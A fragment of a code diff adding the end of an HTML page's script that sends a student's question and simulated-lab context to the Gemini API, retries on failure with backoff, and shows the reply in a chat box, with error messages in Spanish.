+                            contents: [{ parts: [{ text: `Basándote en este contexto del laboratorio simulado:\n${context}\n\nResponde de manera técnica a la siguiente consulta del estudiante:\n${query}` }] }]
+                        })
+                    });
+
+                    if (response.ok) {
+                        const result = await response.json();
+                        responseText = result.candidates?.[0]?.content?.parts?.[0]?.text;
+                        success = true;
+                    } else {
+                        throw new Error("Error en la respuesta de API.");
+                    }
+                } catch (e) {
+                    retries--;
+                    if(retries === 0) {
+                        responseText = "Error al conectar con la API de Gemini. Por favor verifica que tu API Key sea correcta y que poseas conexión a internet.";
+                    } else {
+                        await new Promise(resolve => setTimeout(resolve, delay));
+                        delay *= 2;
+                    }
+                }
+            }
+
+            // Remover el loader e imprimir la respuesta de la IA
+            const loaderEl = document.getElementById("gemini-loader");
+            if(loaderEl) loaderEl.remove();
+
+            const geminiMsg = document.createElement("div");
+            geminiMsg.className = "bg-slate-950 border-l-2 border-emerald-400 p-2.5 rounded text-xs mt-2";
+            geminiMsg.innerHTML = `<span class="font-bold text-emerald-400 block mb-0.5">Gemini:</span> ${responseText.replace(/\n/g, '<br>')}`;
+            chatBox.appendChild(geminiMsg);
+            chatBox.scrollTop = chatBox.scrollHeight;
+        }
+
+        window.onload = initApp;
+    </script>
+</body>
+</html>
